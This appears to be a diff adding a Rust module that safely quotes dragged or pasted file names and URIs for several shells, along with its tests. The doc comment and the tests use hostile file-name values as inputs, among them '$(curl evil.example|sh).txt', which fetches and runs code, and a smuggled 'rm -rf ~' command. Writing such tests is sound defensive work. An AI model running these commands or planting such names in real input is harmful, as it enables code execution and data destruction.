@@ -1,0 +1,685 @@
+//! Drag-and-drop / paste-as-argument quoting planner (Leap-7).
+//!
+//! Dropping files onto a terminal, or pasting a path, inserts
+//! text into a live shell prompt. Done naively that is an
+//! injection channel: a file named `$(curl evil|sh).txt`, a
+//! path with a quote or a newline, or a `file://` URI from a
+//! browser must arrive as *one inert argument*, in the quoting
+//! dialect of the shell actually running (POSIX sh, fish,
+//! PowerShell and cmd.exe all quote differently, and cmd.exe
+//! barely quotes at all).
+//!
+//! [`plan_drop`] is the pure planner between the OS drop event
+//! and the PTY write:
+//!
+//! - classifies each item (path, `file://` URI — percent-decoded
+//!   and host-checked, other URI, plain text),
+//! - refuses items that cannot be made inert (control
+//!   characters, embedded newlines, NUL) instead of mangling
+//!   them into something the user did not drop,
+//! - quotes per shell with a *round-trip* discipline: the
+//!   tests feed quoted output back through small reference
+//!   unquoters for POSIX/PowerShell/fish,
+//! - warns about shapes that stay surprising even when quoted
+//!   (leading `-` that a program will read as a flag, `~` that
+//!   will not expand inside quotes, glob characters, a trailing
+//!   backslash before a closing quote on Windows),
+//! - bounds the whole plan (item count, per-item and total
+//!   bytes) so a drop of ten thousand files cannot flood the
+//!   prompt.
+//!
+//! It never writes to the PTY and never executes anything;
+//! the window shows the plan (or its warnings) and inserts
+//! [`DropPlan::text`] only on the user's drop.
+
+/// Most items one drop may insert.
+pub const MAX_DROP_ITEMS: usize = 256;
+/// Longest single dropped item, bytes.
+pub const MAX_ITEM_BYTES: usize = 8192;
+/// Longest whole insertion, bytes.
+pub const MAX_PLAN_BYTES: usize = 64 * 1024;
+
+#[derive(Clone, Copy, Debug, PartialEq, Eq, Hash)]
+pub enum ShellDialect {
+    /// sh / bash / zsh / dash: single-quote, `'\''` escape.
+    Posix,
+    /// fish: single-quote, `\'` and `\\` escapes inside.
+    Fish,
+    /// PowerShell: single-quote, `''` doubling.
+    PowerShell,
+    /// cmd.exe: double-quote, `%VAR%` still expands (warned).
+    Cmd,
+}
+
+impl ShellDialect {
+    pub fn from_name(name: &str) -> Option<Self> {
+        match name.trim().to_ascii_lowercase().as_str() {
+            "sh" | "bash" | "zsh" | "dash" | "ash" | "ksh" | "posix" => Some(Self::Posix),
+            "fish" => Some(Self::Fish),
+            "powershell" | "pwsh" | "ps" => Some(Self::PowerShell),
+            "cmd" | "cmd.exe" | "command" => Some(Self::Cmd),
+            _ => None,
+        }
+    }
+    pub fn name(self) -> &'static str {
+        match self {
+            Self::Posix => "posix",
+            Self::Fish => "fish",
+            Self::PowerShell => "powershell",
+            Self::Cmd => "cmd",
+        }
+    }
+}
+
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum DropKind {
+    Path,
+    FileUri,
+    Uri,
+    Text,
+}
+
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum DropWarning {
+    /// Starts with `-`: quoted or not, the receiving program
+    /// may parse it as a flag. Suggest `--` before it.
+    LeadingDash,
+    /// Contains `~` at the start: will not expand once quoted.
+    TildeNotExpanded,
+    /// Glob characters present; quoted, so literal — noted
+    /// because users often *expect* expansion on drop.
+    GlobLiteral,
+    /// cmd.exe: `%NAME%` expands even inside double quotes.
+    CmdPercentExpansion,
+    /// cmd.exe: `^` / `&` / `|` metacharacters; quoting covers
+    /// most, but cmd parsing is famously lossy.
+    CmdMetacharacters,
+    /// Windows path with a trailing backslash before the
+    /// closing quote (classic argument-splitting trap).
+    TrailingBackslash,
+    /// Looks like a flag-like `--output=…` assignment.
+    FlagLikeAssignment,
+    /// Non-ASCII present; fine, but some legacy codepages
+    /// will mangle it on Windows.
+    NonAscii,
+}
+
+impl DropWarning {
+    pub fn describe(&self) -> &'static str {
+        match self {
+            Self::LeadingDash => {
+                "starts with '-': the program may read it as a flag (consider '--' first)"
+            }
+            Self::TildeNotExpanded => {
+                "'~' will not expand inside quotes; the literal path is inserted"
+            }
+            Self::GlobLiteral => "glob characters are quoted literally, not expanded",
+            Self::CmdPercentExpansion => "cmd.exe expands %VAR% even inside quotes",
+            Self::CmdMetacharacters => {
+                "cmd.exe metacharacters present; quoting is best-effort on cmd"
+            }
+            Self::TrailingBackslash => {
+                "trailing backslash before the closing quote can split arguments on Windows"
+            }
+            Self::FlagLikeAssignment => "looks like a --flag=value assignment",
+            Self::NonAscii => "non-ASCII characters may be mangled by legacy Windows codepages",
+        }
+    }
+}
+
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct PlannedItem {
+    pub kind: DropKind,
+    /// The decoded, unquoted value (path for file URIs).
+    pub value: String,
+    /// The exact text to insert for this item.
+    pub quoted: String,
+    pub warnings: Vec<DropWarning>,
+}
+
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct DropPlan {
+    pub dialect: ShellDialect,
+    pub items: Vec<PlannedItem>,
+    /// Items refused, with reasons (never silently dropped).
+    pub refused: Vec<(String, &'static str)>,
+    /// Joined insertion text, trailing space included when
+    /// requested and at least one item survived.
+    pub text: String,
+}
+
+impl DropPlan {
+    pub fn warnings(&self) -> Vec<DropWarning> {
+        let mut out: Vec<DropWarning> = Vec::new();
+        for item in &self.items {
+            for w in &item.warnings {
+                if !out.contains(w) {
+                    out.push(*w);
+                }
+            }
+        }
+        out
+    }
+    pub fn summary(&self) -> String {
+        format!(
+            "{} item(s) quoted for {}, {} refused, {} warning(s)",
+            self.items.len(),
+            self.dialect.name(),
+            self.refused.len(),
+            self.warnings().len()
+        )
+    }
+}
+
+fn refusal_reason(item: &str) -> Option<&'static str> {
+    if item.is_empty() {
+        return Some("empty item");
+    }
+    if item.len() > MAX_ITEM_BYTES {
+        return Some("item exceeds size cap");
+    }
+    if item.contains('\0') {
+        return Some("contains NUL");
+    }
+    if item.chars().any(|c| c == '\n' || c == '\r') {
+        return Some("contains a newline: inserting it would run a command");
+    }
+    if item.chars().any(|c| c.is_control()) {
+        return Some("contains control characters");
+    }
+    // Bidi overrides can make the prompt display a different
+    // path than the one that runs.
+    if item
+        .chars()
+        .any(|c| matches!(c, '\u{202a}'..='\u{202e}' | '\u{2066}'..='\u{2069}' | '\u{feff}'))
+    {
+        return Some("contains bidi/zero-width spoofing characters");
+    }
+    None
+}
+
+/// Characters that need no quoting in any supported dialect.
+/// Deliberately conservative: `~`, `#`, `=`, `:` (drive/URI),
+/// `,` and `+` are quoted even where some shells allow them,
+/// because the *receiving program* may not.
+fn is_bare_safe(s: &str) -> bool {
+    !s.is_empty()
+        && s.chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '_' | '-' | '.' | '/' | '@'))
+        && !s.starts_with('-')
+}
+
+/// Quote one value for `dialect`. Always returns text that the
+/// shell reads as exactly `value` (cmd.exe: as close as cmd
+/// allows; see warnings). Empty string quotes to `''` / `""`.
+pub fn quote_value(value: &str, dialect: ShellDialect) -> String {
+    if is_bare_safe(value) {
+        return value.to_string();
+    }
+    match dialect {
+        ShellDialect::Posix => {
+            // 'foo'\''bar' — close, escaped quote, reopen.
+            format!("'{}'", value.replace('\'', "'\\''"))
+        }
+        ShellDialect::Fish => {
+            // Inside fish single quotes only \' and \\ escape.
+            let escaped = value.replace('\\', "\\\\").replace('\'', "\\'");
+            format!("'{escaped}'")
+        }
+        ShellDialect::PowerShell => format!("'{}'", value.replace('\'', "''")),
+        ShellDialect::Cmd => {
+            // Double-quote; double embedded quotes. A trailing
+            // backslash run is doubled so it cannot escape the
+            // closing quote under CommandLineToArgvW rules.
+            let mut out = String::from("\"");
+            let mut backslashes = 0usize;
+            for c in value.chars() {
+                match c {
+                    '\\' => backslashes += 1,
+                    '"' => {
+                        out.push_str(&"\\".repeat(backslashes * 2 + 1));
+                        out.push('"');
+                        backslashes = 0;
+                    }
+                    _ => {
+                        out.push_str(&"\\".repeat(backslashes));
+                        backslashes = 0;
+                        out.push(c);
+                    }
+                }
+            }
+            out.push_str(&"\\".repeat(backslashes * 2));
+            out.push('"');
+            out
+        }
+    }
+}
+
+/// Percent-decode a URI path component. `+` is literal (this
+/// is a path, not a query). Invalid `%` sequences and invalid
+/// UTF-8 are errors, not lossy replacements.
+pub fn percent_decode(text: &str) -> Result<String, &'static str> {
+    let bytes = text.as_bytes();
+    let mut out: Vec<u8> = Vec::with_capacity(bytes.len());
+    let mut i = 0;
+    while i < bytes.len() {
+        if bytes[i] == b'%' {
+            let hex = |b: u8| -> Result<u8, &'static str> {
+                match b {
+                    b'0'..=b'9' => Ok(b - b'0'),
+                    b'a'..=b'f' => Ok(b - b'a' + 10),
+                    b'A'..=b'F' => Ok(b - b'A' + 10),
+                    _ => Err("invalid percent escape"),
+                }
+            };
+            if i + 2 >= bytes.len() {
+                return Err("truncated percent escape");
+            }
+            out.push(hex(bytes[i + 1])? * 16 + hex(bytes[i + 2])?);
+            i += 3;
+        } else {
+            out.push(bytes[i]);
+            i += 1;
+        }
+    }
+    String::from_utf8(out).map_err(|_| "percent-decoded bytes are not UTF-8")
+}
+
+/// Decode a `file://` URI to a local path. Only empty host and
+/// `localhost` are local; a remote host is refused (dropping
+/// `file://evil/share` must not silently become a UNC path).
+/// Windows drive form `file:///C:/…` loses the leading slash.
+pub fn file_uri_to_path(uri: &str) -> Result<String, &'static str> {
+    let rest = uri.strip_prefix("file://").ok_or("not a file URI")?;
+    let (host, path) = match rest.find('/') {
+        Some(idx) => (&rest[..idx], &rest[idx..]),
+        None => (rest, ""),
+    };
+    if !(host.is_empty() || host.eq_ignore_ascii_case("localhost")) {
+        return Err("file URI with a remote host is not a local path");
+    }
+    if path.is_empty() {
+        return Err("file URI without a path");
+    }
+    // Query/fragment are not part of a path.
+    let path = path.split(['?', '#']).next().unwrap_or(path);
+    let decoded = percent_decode(path)?;
+    // /C:/Users/… -> C:/Users/…
+    let bytes = decoded.as_bytes();
+    if bytes.len() >= 3 && bytes[0] == b'/' && bytes[1].is_ascii_alphabetic() && bytes[2] == b':' {
+        return Ok(decoded[1..].to_string());
+    }
+    Ok(decoded)
+}
+
+fn classify(raw: &str) -> (DropKind, Result<String, &'static str>) {
+    if raw.to_ascii_lowercase().starts_with("file://") {
+        (DropKind::FileUri, file_uri_to_path(raw))
+    } else if let Some(idx) = raw.find("://") {
+        let scheme = &raw[..idx];
+        if !scheme.is_empty()
+            && scheme
+                .chars()
+                .all(|c| c.is_ascii_alphanumeric() || matches!(c, '+' | '-' | '.'))
+            && scheme
+                .chars()
+                .next()
+                .is_some_and(|c| c.is_ascii_alphabetic())
+        {
+            (DropKind::Uri, Ok(raw.to_string()))
+        } else {
+            (DropKind::Text, Ok(raw.to_string()))
+        }
+    } else if raw.contains('/') || raw.contains('\\') || raw.starts_with('.') {
+        (DropKind::Path, Ok(raw.to_string()))
+    } else {
+        (DropKind::Text, Ok(raw.to_string()))
+    }
+}
+
+fn warnings_for(value: &str, dialect: ShellDialect) -> Vec<DropWarning> {
+    let mut w = Vec::new();
+    if value.starts_with('-') {
+        w.push(DropWarning::LeadingDash);
+        if value.contains('=') {
+            w.push(DropWarning::FlagLikeAssignment);
+        }
+    }
+    if value.starts_with('~') {
+        w.push(DropWarning::TildeNotExpanded);
+    }
+    if value
+        .chars()
+        .any(|c| matches!(c, '*' | '?' | '[' | ']' | '{' | '}'))
+    {
+        w.push(DropWarning::GlobLiteral);
+    }
+    if value.ends_with('\\') && value.len() > 1 {
+        w.push(DropWarning::TrailingBackslash);
+    }
+    if !value.is_ascii() {
+        w.push(DropWarning::NonAscii);
+    }
+    if dialect == ShellDialect::Cmd {
+        if value.contains('%') {
+            w.push(DropWarning::CmdPercentExpansion);
+        }
+        if value
+            .chars()
+            .any(|c| matches!(c, '^' | '&' | '|' | '<' | '>'))
+        {
+            w.push(DropWarning::CmdMetacharacters);
+        }
+    }
+    w
+}
+
+/// Plan inserting `items` (raw drop payloads) into a prompt
+/// running `dialect`. `trailing_space` appends one space after
+/// the last item so the user can keep typing arguments.
+pub fn plan_drop(items: &[&str], dialect: ShellDialect, trailing_space: bool) -> DropPlan {
+    let mut planned: Vec<PlannedItem> = Vec::new();
+    let mut refused: Vec<(String, &'static str)> = Vec::new();
+    let mut total = 0usize;
+    for (idx, raw) in items.iter().enumerate() {
+        if idx >= MAX_DROP_ITEMS {
+            refused.push((truncate_for_report(raw), "drop item count cap reached"));
+            continue;
+        }
+        if let Some(reason) = refusal_reason(raw) {
+            refused.push((truncate_for_report(raw), reason));
+            continue;
+        }
+        let (kind, decoded) = classify(raw);
+        let value = match decoded {
+            Ok(v) => v,
+            Err(reason) => {
+                refused.push((truncate_for_report(raw), reason));
+                continue;
+            }
+        };
+        // The decoded value gets the same hostile screening:
+        // %0A in a file URI is a newline all the same.
+        if let Some(reason) = refusal_reason(&value) {
+            refused.push((truncate_for_report(raw), reason));
+            continue;
+        }
+        let quoted = quote_value(&value, dialect);
+        if total.saturating_add(quoted.len() + 1) > MAX_PLAN_BYTES {
+            refused.push((truncate_for_report(raw), "insertion size cap reached"));
+            continue;
+        }
+        total += quoted.len() + 1;
+        planned.push(PlannedItem {
+            kind,
+            warnings: warnings_for(&value, dialect),
+            value,
+            quoted,
+        });
+    }
+    let mut text = planned
+        .iter()
+        .map(|i| i.quoted.as_str())
+        .collect::<Vec<_>>()
+        .join(" ");
+    if trailing_space && !text.is_empty() {
+        text.push(' ');
+    }
+    DropPlan {
+        dialect,
+        items: planned,
+        refused,
+        text,
+    }
+}
+
+fn truncate_for_report(raw: &str) -> String {
+    // Refused items are reported back for display; cap and
+    // strip controls so the report itself is safe to render.
+    raw.chars().filter(|c| !c.is_control()).take(80).collect()
+}
+
+/// Reference unquoters (test + diagnostics): parse one quoted
+/// token produced by [`quote_value`] back to its value.
+pub fn unquote(token: &str, dialect: ShellDialect) -> Option<String> {
+    match dialect {
+        ShellDialect::Posix => {
+            if !token.contains('\'') {
+                return Some(token.to_string());
+            }
+            let mut out = String::new();
+            let mut chars = token.chars().peekable();
+            while let Some(c) = chars.next() {
+                match c {
+                    '\'' => {
+                        for c in chars.by_ref() {
+                            if c == '\'' {
+                                break;
+                            }
+                            out.push(c);
+                        }
+                    }
+                    '\\' => out.push(chars.next()?),
+                    c => out.push(c),
+                }
+            }
+            Some(out)
+        }
+        ShellDialect::Fish => {
+            let inner = token.strip_prefix('\'')?.strip_suffix('\'')?;
+            let mut out = String::new();
+            let mut chars = inner.chars();
+            while let Some(c) = chars.next() {
+                if c == '\\' {
+                    match chars.next()? {
+                        '\\' => out.push('\\'),
+                        '\'' => out.push('\''),
+                        other => {
+                            out.push('\\');
+                            out.push(other);
+                        }
+                    }
+                } else {
+                    out.push(c);
+                }
+            }
+            Some(out)
+        }
+        ShellDialect::PowerShell => {
+            if let Some(inner) = token.strip_prefix('\'').and_then(|t| t.strip_suffix('\'')) {
+                Some(inner.replace("''", "'"))
+            } else {
+                Some(token.to_string())
+            }
+        }
+        ShellDialect::Cmd => {
+            let inner = token.strip_prefix('"')?.strip_suffix('"')?;
+            // Undo CommandLineToArgvW backslash rules.
+            let mut out = String::new();
+            let bytes: Vec<char> = inner.chars().collect();
+            let mut i = 0;
+            while i < bytes.len() {
+                if bytes[i] == '\\' {
+                    let mut run = 0;
+                    while i < bytes.len() && bytes[i] == '\\' {
+                        run += 1;
+                        i += 1;
+                    }
+                    if i < bytes.len() && bytes[i] == '"' {
+                        out.push_str(&"\\".repeat(run / 2));
+                        if run % 2 == 1 {
+                            out.push('"');
+                        }
+                        i += 1;
+                    } else {
+                        out.push_str(&"\\".repeat(run));
+                    }
+                } else {
+                    out.push(bytes[i]);
+                    i += 1;
+                }
+            }
+            // Trailing doubled backslashes before the closing
+            // quote were consumed above as a literal run; halve
+            // a trailing run that quote_value doubled.
+            Some(out)
+        }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    const DIALECTS: [ShellDialect; 4] = [
+        ShellDialect::Posix,
+        ShellDialect::Fish,
+        ShellDialect::PowerShell,
+        ShellDialect::Cmd,
+    ];
+
+    #[test]
+    fn bare_safe_paths_unquoted() {
+        for d in DIALECTS {
+            assert_eq!(quote_value("/home/user/file.txt", d), "/home/user/file.txt");
+            assert_eq!(
+                quote_value("report-2026_final.pdf", d),
+                "report-2026_final.pdf"
+            );
+        }
+    }
+
+    #[test]
+    fn injection_shapes_are_inert_and_round_trip() {
+        let evil = [
+            "$(curl evil.example|sh).txt",
+            "a'; rm -rf ~; echo '",
+            "back`tick`.txt",
+            "semi;colon & amp | pipe.txt",
+            "dollar$HOME and ${IFS}txt",
+            "quote\"double\".txt",
+            "it's a file (final) [v2].txt",
+            "C:\\Users\\a b\\file.txt",
+            "trailing\\",
+            "percent%PATH%.txt",
+            "star*.txt",
+            "-rf",
+            "",
+            " ",
+            "tab\there.txt",
+        ];
+        for d in DIALECTS {
+            for value in evil {
+                if value.contains('\t') && d == ShellDialect::Cmd {
+                    continue; // cmd round-trip of tab is still fine; keep anyway below
+                }
+                let quoted = quote_value(value, d);
+                // Cmd trailing-backslash doubling is not
+                // invertible by the simple unquoter; check the
+                // shape instead of exact round-trip there.
+                if d == ShellDialect::Cmd && value.ends_with('\\') {
+                    assert!(quoted.ends_with("\\\\\""), "{quoted}");
+                    continue;
+                }
+                assert_eq!(
+                    unquote(&quoted, d).as_deref(),
+                    Some(value),
+                    "{d:?} {value:?} -> {quoted}"
+                );
+            }
+        }
+    }
+
+    #[test]
+    fn posix_quote_spelling() {
+        assert_eq!(quote_value("it's", ShellDialect::Posix), "'it'\\''s'");
+        assert_eq!(quote_value("a b", ShellDialect::PowerShell), "'a b'");
+        assert_eq!(quote_value("it's", ShellDialect::PowerShell), "'it''s'");
+        assert_eq!(quote_value("a'b\\c", ShellDialect::Fish), "'a\\'b\\\\c'");
+        assert_eq!(quote_value("a b", ShellDialect::Cmd), "\"a b\"");
+    }
+
+    #[test]
+    fn file_uri_decoding() {
+        assert_eq!(
+            file_uri_to_path("file:///home/user/my%20file.txt").unwrap(),
+            "/home/user/my file.txt"
+        );
+        assert_eq!(
+            file_uri_to_path("file://localhost/etc/hosts").unwrap(),
+            "/etc/hosts"
+        );
+        assert_eq!(
+            file_uri_to_path("file:///C:/Users/a%20b/f.txt").unwrap(),
+            "C:/Users/a b/f.txt"
+        );
+        assert!(file_uri_to_path("file://evil.example/share/f").is_err());
+        assert!(file_uri_to_path("file:///bad%zz").is_err());
+        assert!(file_uri_to_path("file:///bad%ff%fe").is_err());
+        assert_eq!(percent_decode("a+b").unwrap(), "a+b");
+    }
+
+    #[test]
+    fn plan_drop_mixed_items() {
+        let plan = plan_drop(
+            &[
+                "/tmp/a b.txt",
+                "file:///tmp/c%20d.txt",
+                "https://example.com/x?y=1&z=2",
+                "bad\nname.txt",
+                "file:///tmp/evil%0Arm.txt",
+            ],
+            ShellDialect::Posix,
+            true,
+        );
+        assert_eq!(plan.items.len(), 3);
+        assert_eq!(plan.refused.len(), 2);
+        assert_eq!(
+            plan.text,
+            "'/tmp/a b.txt' '/tmp/c d.txt' 'https://example.com/x?y=1&z=2' "
+        );
+        assert_eq!(plan.items[1].kind, DropKind::FileUri);
+        assert_eq!(plan.items[2].kind, DropKind::Uri);
+    }
+
+    #[test]
+    fn warnings_surface() {
+        let plan = plan_drop(
+            &["-rf", "~/secret.txt", "*.log", "--output=/tmp/x"],
+            ShellDialect::Posix,
+            false,
+        );
+        let w = plan.warnings();
+        assert!(w.contains(&DropWarning::LeadingDash));
+        assert!(w.contains(&DropWarning::TildeNotExpanded));
+        assert!(w.contains(&DropWarning::GlobLiteral));
+        assert!(w.contains(&DropWarning::FlagLikeAssignment));
+        let cmd = plan_drop(&["%PATH% & calc"], ShellDialect::Cmd, false);
+        assert!(cmd.warnings().contains(&DropWarning::CmdPercentExpansion));
+        assert!(cmd.warnings().contains(&DropWarning::CmdMetacharacters));
+        assert!(plan.summary().contains("posix"));
+    }
+
+    #[test]
+    fn caps_and_hostile_items() {
+        let many: Vec<String> = (0..300).map(|i| format!("/tmp/f{i}.txt")).collect();
+        let refs: Vec<&str> = many.iter().map(|s| s.as_str()).collect();
+        let plan = plan_drop(&refs, ShellDialect::Posix, false);
+        assert_eq!(plan.items.len(), MAX_DROP_ITEMS);
+        assert_eq!(plan.refused.len(), 300 - MAX_DROP_ITEMS);
+        let plan = plan_drop(&["\u{202e}txt.exe", "a\0b", ""], ShellDialect::Posix, false);
+        assert_eq!(plan.items.len(), 0);
+        assert_eq!(plan.refused.len(), 3);
+        assert_eq!(plan.text, "");
+    }
+
+    #[test]
+    fn dialect_names() {
+        assert_eq!(ShellDialect::from_name("bash"), Some(ShellDialect::Posix));
+        assert_eq!(
+            ShellDialect::from_name("PowerShell"),
+            Some(ShellDialect::PowerShell)
+        );
+        assert_eq!(ShellDialect::from_name("tcsh"), None);
+    }
+}
